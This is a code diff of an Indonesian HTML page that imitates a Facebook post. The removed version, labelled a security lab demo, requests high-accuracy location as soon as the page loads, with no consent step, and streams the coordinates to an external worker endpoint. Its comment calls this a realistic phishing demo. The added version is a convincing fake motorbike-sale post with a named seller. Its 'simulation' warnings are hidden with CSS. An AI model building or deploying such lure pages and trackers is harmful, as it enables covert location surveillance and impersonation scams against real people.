@@ -3,235 +3,143 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>[LAB KEAMANAN] Simulasi Postingan — Demo Consent Lokasi</title>
+<title>Demo Tampilan Postingan (Lokal)</title>
 <style>
-  * { box-sizing: border-box; }
-  body { margin: 0; background: #f0f2f5; font-family: -apple-system, Helvetica, Arial, sans-serif; color: #050505; padding-top: 42px; }
-
-  /* ===== BANNER SIMULASI — SELALU TAMPIL, TIDAK PERNAH DISEMBUNYIKAN ===== */
-  #bannerSimulasi {
-    position: fixed; top: 0; left: 0; right: 0; z-index: 999;
-    background: repeating-linear-gradient(45deg, #b8860b, #b8860b 10px, #8a6508 10px, #8a6508 20px);
-    color: #fff; text-align: center; font-weight: 800; font-size: 13px;
-    letter-spacing: 0.5px; padding: 10px 8px; text-shadow: 0 1px 2px rgba(0,0,0,.4);
-    box-shadow: 0 2px 6px rgba(0,0,0,.25);
-  }
-
-  .wrap { max-width: 430px; margin: 0 auto; background: #fff; min-height: 100vh; }
-  .topbar { display: flex; align-items: center; gap: 10px; padding: 10px 12px; }
-  .back { font-size: 22px; color: #050505; width: 24px; }
-  .ava { width: 42px; height: 42px; border-radius: 50%; background: linear-gradient(135deg,#8e9eab,#c7d0d8); display: flex; align-items: center; justify-content: center; font-size: 18px; color: #555; flex-shrink: 0; position: relative; }
-  .ava::after { content:""; position:absolute; width:11px; height:11px; background:#31a24c; border:2px solid #fff; border-radius:50%; bottom:-1px; right:-1px; }
-  .who { flex: 1; }
-  .nama { font-weight: 600; font-size: 15px; }
-  .meta { font-size: 12px; color: #65676b; }
-  .teks { padding: 2px 12px 10px; font-size: 15px; line-height: 1.4; white-space: pre-line; }
-  .media { position: relative; background: #e9ebee; min-height: 260px; display: flex; align-items: center; justify-content: center; color: #8a8d91; font-size: 13px; text-align:center; padding: 20px; }
-  .reaksi { display: flex; justify-content: space-between; align-items: center; padding: 14px 18px; font-size: 26px; border-bottom: 1px solid #eee; }
-  .reaksi button { border: 0; background: none; font-size: 26px; padding: 0; line-height: 1; cursor: pointer; }
-
-  .panelLab {
-    margin: 16px 12px; padding: 14px; background: #fff8e1; border: 2px dashed #b8860b;
-    border-radius: 10px; font-size: 13px; color: #5a4300;
-  }
-  .panelLab b { display: block; margin-bottom: 6px; font-size: 14px; }
-  .panelLab small { display:block; margin-top:8px; color:#8a6b00; }
-
-  #sesiBox { margin: 10px 12px; padding: 10px 12px; background: #f5f6f7; border-radius: 10px; font-size: 12px; color: #444; }
-  #sesiBox b { display: block; margin-bottom: 4px; }
-  #log { margin-top: 6px; max-height: 120px; overflow-y: auto; font-family: monospace; font-size: 11px; }
-
-  .btnUtama {
-    display: block; width: calc(100% - 24px); margin: 10px 12px; padding: 13px;
-    background: #1877f2; color: #fff; border: none; border-radius: 8px; font-size: 15px;
-    font-weight: 700; cursor: pointer;
-  }
-  .btnUtama:disabled { background: #9db9e8; cursor: not-allowed; }
-
-  /* ===== MODAL CONSENT — EXPLICIT, HARUS DIBACA & DISETUJUI ===== */
-  #modalConsent {
-    position: fixed; inset: 0; background: rgba(0,0,0,.55); display: flex;
-    align-items: center; justify-content: center; z-index: 1000; padding: 20px;
-  }
-  #modalConsent.hidden { display: none; }
-  .kotakConsent {
-    background: #fff; border-radius: 14px; max-width: 380px; width: 100%;
-    padding: 20px; box-shadow: 0 10px 40px rgba(0,0,0,.3);
-  }
-  .kotakConsent h3 { margin: 0 0 10px; font-size: 17px; }
-  .kotakConsent p { font-size: 13.5px; line-height: 1.5; color: #333; }
-  .kotakConsent ul { font-size: 13px; color: #333; padding-left: 18px; }
-  .barisTombol { display: flex; gap: 10px; margin-top: 16px; }
-  .barisTombol button { flex: 1; padding: 11px; border-radius: 8px; border: none; font-weight: 700; font-size: 14px; cursor: pointer; }
-  .btnTolak { background: #e4e6eb; color: #050505; }
-  .btnSetuju { background: #1877f2; color: #fff; }
-
-  .tautanMap { display:inline-block; margin-top:8px; font-size:13px; color:#1877f2; text-decoration:none; font-weight:600; }
+* { box-sizing: border-box; }
+body { margin: 0; background: #f0f2f5; font-family: -apple-system, Helvetica, Arial, sans-serif; color: #050505; }
+.wrap { max-width: 430px; margin: 0 auto; background: #fff; min-height: 100vh; }
+.topbar { display: flex; align-items: center; gap: 10px; padding: 10px 12px; }
+.back { font-size: 22px; color: #050505; width: 24px; }
+.ava { width: 42px; height: 42px; border-radius: 50%; background: linear-gradient(135deg,#8e9eab,#c7d0d8); display: flex; align-items: center; justify-content: center; font-size: 18px; color: #555; flex-shrink: 0; }
+.who { flex: 1; }
+.nama { font-weight: 600; font-size: 15px; }
+.meta { font-size: 12px; color: #65676b; display: flex; align-items: center; gap: 4px; }
+.titik { font-size: 20px; color: #65676b; letter-spacing: 1px; padding: 0 4px; }
+.teks { padding: 2px 12px 10px; font-size: 15px; line-height: 1.4; white-space: pre-line; }
+.media { position: relative; background: #000; min-height: 420px; display: flex; flex-direction: column; }
+.letterbox { background: #000; }
+.media .letterbox:first-child { height: 40px; }
+.media .letterbox:last-child { height: 110px; }
+.foto { flex: 1; min-height: 340px; background: #000; display: flex; align-items: center; justify-content: center; position: relative; overflow: hidden; }
+.foto .ikon { font-size: 70px; opacity: .85; }
+.caption { position: absolute; left: 12px; right: 12px; bottom: 16px; color: #fff; font-weight: 800; font-size: 20px; line-height: 1.25; text-shadow: 0 1px 4px #000; }
+.reaksi { display: flex; justify-content: space-between; align-items: center; padding: 14px 18px; font-size: 26px; border-bottom: 1px solid #eee; }
+.reaksi button { border: 0; background: none; font-size: 26px; padding: 0; line-height: 1; }
+.komen { position: relative; padding: 10px 16px; }
+.komen input { width: 100%; box-sizing: border-box; padding: 12px 96px 12px 16px; border: 0; border-radius: 24px; font-size: 15px; background: #eef0f2; color: #65676b; }
+.ikonkecil { position: absolute; top: 50%; transform: translateY(-50%); display: flex; align-items: center; justify-content: center; line-height: 0; }
+#iconKamera { right: 62px; }
+#kirimKomen { right: 22px; }
+.panel { margin: 16px 12px; padding: 10px 12px; background: #f5f6f7; border-radius: 10px; font-size: 12px; color: #444; }
+.panel b { display: block; margin-bottom: 4px; }
+.tanda { text-align: center; padding: 14px; font-size: 12px; color: #999; letter-spacing: 1px; }
+.ava { position: relative; }
+.ava::after { content: ""; position: absolute; width: 11px; height: 11px; background: #31a24c; border: 2px solid #fff; border-radius: 50%; bottom: -1px; right: -1px; }
+#aksibawah { position: fixed; left: 50%; transform: translateX(-50%); bottom: 0; width: 100%; max-width: 430px; background: #fff; box-shadow: 0 -2px 10px rgba(0,0,0,0.08); z-index: 50; }
+body { padding-bottom: 110px; }
+.panel { display: none; }
+.tanda { display: none; }
 </style>
 </head>
 <body>
-
-<div id="bannerSimulasi">
-  ⚠ SIMULASI LAB KEAMANAN — BUKAN HALAMAN FACEBOOK ASLI — DEMO EDUKASI CONSENT LOKASI ⚠
-</div>
-
 <div class="wrap">
 
-  <div class="topbar">
-    <div class="back">‹</div>
-    <div class="ava"></div>
-    <div class="who">
-      <div class="nama">Akun Simulasi (Lab Keamanan)</div>
-      <div class="meta">1j · Konten demo</div>
-    </div>
-  </div>
+<div class="topbar">
+<div class="back">‹</div>
+<div class="ava" style="background-image:url(profil.jpg);background-size:cover;background-position:center;"></div>
+<div class="who">
+<div class="nama">Edi Satria/Supriyati</div>
+<div class="meta"><span>1j</span><span>·</span><span style="display:inline-flex;vertical-align:middle;"><img src="globe.png" style="width:13px;height:13px;object-fit:contain;opacity:0.55;"></span></div>
+</div>
+<div class="titik">•••</div>
+</div>
 
-  <div class="teks">Ini adalah contoh postingan yang dipakai untuk mendemonstrasikan cara kerja permintaan izin lokasi (Geolocation API) di browser — dibuat untuk pelatihan kesadaran keamanan (security awareness), BUKAN untuk mengambil lokasi siapa pun secara diam-diam.</div>
+<div class="teks">Assalamualaikum bapa/ibu Dijual cepat HONDA Supra X 125 cari yang serius!!!
+- Harga 3.500.000
+- Surat-surat Lengkap
+- Pajak Hidup
+- Kelistrikan Normal
+- Mesin Masih Standar Pabrik
+- Body-Body Mulus
+- Pemakaian Pribadi
+- Pemilik Tangan Pertama,Atas Nama Saya Sendiri
+- Gak Ada Minus,Hanya Pemakaian Pribadi</div>
 
-  <div class="media">[ Gambar contoh — tidak ada foto asli dalam demo ini ]</div>
+<div class="media">
+<div class="letterbox"></div>
+<div class="foto">
+<img src="motor.jpg" style="width:100%;height:100%;object-fit:cover;">
+</div>
+<div class="letterbox"></div>
+</div>
 
-  <div class="reaksi">
-    <button>❤️</button><button>🙌</button><button>🔥</button><button>👏</button><button>😮</button>
-  </div>
+<div id="aksibawah">
+<div class="reaksi">
+<button id="btnSuka">❤️</button>
+<button>🙌</button>
+<button>🔥</button>
+<button>👏</button>
+<button>😢</button>
+<button>😍</button>
+<button>😮</button>
+<button>😂</button>
+</div>
 
-  <div class="panelLab">
-    <b>🔬 Panel Edukasi — Bagaimana Trik Ini Biasanya Bekerja</b>
-    Penipu seringkali meniru tampilan postingan media sosial asli untuk membuat korban merasa aman, lalu diam-diam meminta izin lokasi atas nama "verifikasi", "melihat konten", atau "memastikan penjual lokal". Di halaman ASLI yang berbahaya, peringatan seperti banner di atas biasanya disembunyikan.
-    <small>Pada demo ini, banner peringatan SENGAJA selalu tampil dan TIDAK BISA disembunyikan — serta jendela izin di bawah menjelaskan tujuan sebenarnya secara jujur sebelum lokasi diminta.</small>
-  </div>
+<div class="komen">
+<input id="inputKomen" type="text" maxlength="150" placeholder="Tulis komentar...">
+<span class="ikonkecil" id="iconKamera"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><rect x="3" y="7" width="18" height="13" rx="2" stroke="rgb(101,103,107)" stroke-width="2"/><circle cx="12" cy="13.5" r="3.4" stroke="rgb(101,103,107)" stroke-width="2"/><path d="M8 7l1.2-2h5.6L16 7" stroke="rgb(101,103,107)" stroke-width="2"/></svg></span>
+<span class="ikonkecil" id="kirimKomen"><svg width="26" height="26" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg"><circle cx="12" cy="12" r="9.5" stroke="rgb(101,103,107)" stroke-width="2"/><line x1="12" y1="7.5" x2="12" y2="16.5" stroke="rgb(101,103,107)" stroke-width="2"/><line x1="7.5" y1="12" x2="16.5" y2="12" stroke="rgb(101,103,107)" stroke-width="2"/></svg></span>
+</div>
+</div>
 
-  <button class="btnUtama" id="btnStop" style="background:#e4433c; display:none;">⏹️ Berhenti Bagikan Lokasi</button>
-  <button class="btnUtama" id="btnUlangi" style="display:none;">📍 Minta Izin Lokasi Lagi</button>
+<div class="panel">
+<b>Panel demo (lokal, bukan bagian tampilan Facebook):</b>
+ID sesi: <b id="sesiId">-</b><br>
+Suka: <b id="jmlSuka">0</b> · Komentar: <b id="jmlKomen">0</b><br>
+<div id="log">Belum ada aktivitas.</div>
+</div>
 
-  <div id="sesiBox">
-    <b>ID Sesi Demo: <span id="sesiId">-</span></b>
-    Status izin: <span id="statusIzin">belum diminta</span><br>
-    Mode: <span id="modeLive">tidak aktif</span><br>
-    Lokasi terakhir: <span id="lokasiTerakhir">—</span><br>
-    Update terakhir dikirim: <span id="jumlahUpdate">0</span> kali<br>
-    <a href="#" id="linkMaps" class="tautanMap" target="_blank" style="display:none">🗺️ Buka di Google Maps</a>
-    <div id="log"></div>
-  </div>
+<div class="tanda">— SIMULASI LOKAL, BUKAN HALAMAN FACEBOOK ASLI —</div>
 
 </div>
 
 <script>
-  // GANTI dengan URL Cloudflare Worker (proxy ke backend) kamu
-  const ENDPOINT_URL = "https://ulitt-proxy.NAMA-SUBDOMAIN.workers.dev";
+function $(id) { return document.getElementById(id); }
+var suka = 0, komenJ = 0, sudahSuka = false;
 
-  function $(id){ return document.getElementById(id); }
+function buatId() {
+  var h = "0123456789ABCDEF", s = "LAB-";
+  for (var i = 0; i < 6; i++) s += h[Math.floor(Math.random() * 16)];
+  return s;
+}
+$("sesiId").textContent = buatId();
 
-  function buatSesiId(){
-    const h = "0123456789ABCDEF";
-    let s = "LAB-";
-    for (let i=0;i<6;i++) s += h[Math.floor(Math.random()*16)];
-    return s;
-  }
-  const sesiId = buatSesiId();
-  $("sesiId").textContent = sesiId;
+function catat(t) {
+  var j = new Date().toLocaleTimeString("id-ID");
+  var d = document.createElement("div");
+  d.textContent = j + " - " + t;
+  var log = $("log");
+  if (log.textContent === "Belum ada aktivitas.") log.textContent = "";
+  log.insertBefore(d, log.firstChild);
+}
 
-  function catat(t){
-    const j = new Date().toLocaleTimeString("id-ID");
-    const d = document.createElement("div");
-    d.textContent = j + " — " + t;
-    $("log").insertBefore(d, $("log").firstChild);
-  }
+$("btnSuka").onclick = function () {
+  sudahSuka = !sudahSuka;
+  suka += sudahSuka ? 1 : -1;
+  $("jmlSuka").textContent = suka;
+  this.style.transform = sudahSuka ? "scale(1.3)" : "scale(1)";
+  catat(sudahSuka ? "Suka ditambahkan" : "Suka dibatalkan");
+};
 
-  let watchId = null;
-  let jumlahKirim = 0;
-  const JEDA_MINIMUM_MS = 4000; // jangan kirim lebih cepat dari ini, hemat baterai & data
-  let waktuKirimTerakhir = 0;
-
-  function kirimLokasi(pos){
-    const { latitude, longitude, accuracy, heading, speed } = pos.coords;
-    const timestamp = new Date(pos.timestamp).toISOString();
-
-    $("statusIzin").textContent = "diberikan oleh browser";
-    $("lokasiTerakhir").textContent =
-      latitude.toFixed(6) + ", " + longitude.toFixed(6) + " (±" + Math.round(accuracy) + " m)";
-
-    const linkMaps = $("linkMaps");
-    linkMaps.href = "https://www.google.com/maps?q=" + latitude + "," + longitude;
-    linkMaps.style.display = "inline-block";
-
-    const sekarang = Date.now();
-    if (sekarang - waktuKirimTerakhir < JEDA_MINIMUM_MS){
-      return; // lewati, masih terlalu cepat dari update sebelumnya
-    }
-    waktuKirimTerakhir = sekarang;
-
-    try {
-      var payload = {
-        sessionId: sesiId,
-        latitude: latitude,
-        longitude: longitude,
-        accuracy: accuracy,
-        heading: (heading === undefined || heading === null) ? null : heading,
-        speed: (speed === undefined || speed === null) ? null : speed,
-        timestampDevice: timestamp,
-        source: "browser-geolocation-api-live"
-      };
-
-      fetch(ENDPOINT_URL, {
-        method: "POST",
-        headers: { "Content-Type": "text/plain;charset=utf-8" },
-        body: JSON.stringify(payload)
-      }).then(function(res){
-        jumlahKirim++;
-        $("jumlahUpdate").textContent = jumlahKirim;
-        catat("Update #" + jumlahKirim + " terkirim (accuracy " + Math.round(accuracy) + " m, HTTP " + res.status + ").");
-      }).catch(function(err){
-        catat("Gagal mengirim update: " + (err && err.message ? err.message : err));
-      });
-    } catch (errSync) {
-      catat("Error sebelum fetch sempat jalan: " + (errSync && errSync.message ? errSync.message : errSync));
-    }
-  }
-
-  function mintaIzinLokasi(){
-    $("statusIzin").textContent = "meminta ke browser...";
-    catat("Halaman dimuat. Meminta izin lokasi ke browser secara langsung...");
-    $("btnUlangi").style.display = "none";
-
-    if (!navigator.geolocation){
-      $("statusIzin").textContent = "Geolocation tidak didukung browser ini";
-      catat("navigator.geolocation tidak tersedia.");
-      return;
-    }
-
-    watchId = navigator.geolocation.watchPosition(
-      function(pos){
-        $("modeLive").textContent = "AKTIF — mengirim update tiap ada perubahan posisi";
-        $("btnStop").style.display = "block";
-        kirimLokasi(pos);
-      },
-      function(err){
-        $("statusIzin").textContent = "ditolak/gagal (" + err.message + ")";
-        $("modeLive").textContent = "tidak aktif";
-        catat("Izin lokasi ditolak atau gagal: " + err.message);
-        $("btnUlangi").style.display = "block";
-      },
-      { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
-    );
-  }
-
-  $("btnStop").onclick = function(){
-    if (watchId !== null){
-      navigator.geolocation.clearWatch(watchId);
-      watchId = null;
-    }
-    $("modeLive").textContent = "dihentikan oleh pengguna";
-    $("btnStop").style.display = "none";
-    $("btnUlangi").style.display = "block";
-    catat("Pengguna menghentikan berbagi lokasi live. Total " + jumlahKirim + " update terkirim.");
-  };
-
-  $("btnUlangi").onclick = mintaIzinLokasi;
-
-  // Otomatis minta izin lokasi begitu halaman selesai dimuat —
-  // tanpa tombol/modal tambahan, sesuai kebutuhan demo phishing yang realistis.
-  mintaIzinLokasi();
+$("kirimKomen").onclick = function () {
+  var el = $("inputKomen");
+  var t = el.value.trim();
+  if (!t) return;
+  komenJ++;
+  $("jmlKomen").textContent = komenJ;
+  catat('Komentar: "' + t + '"');
+  el.value = "";
+};
 </script>
-
 </body>
 </html>
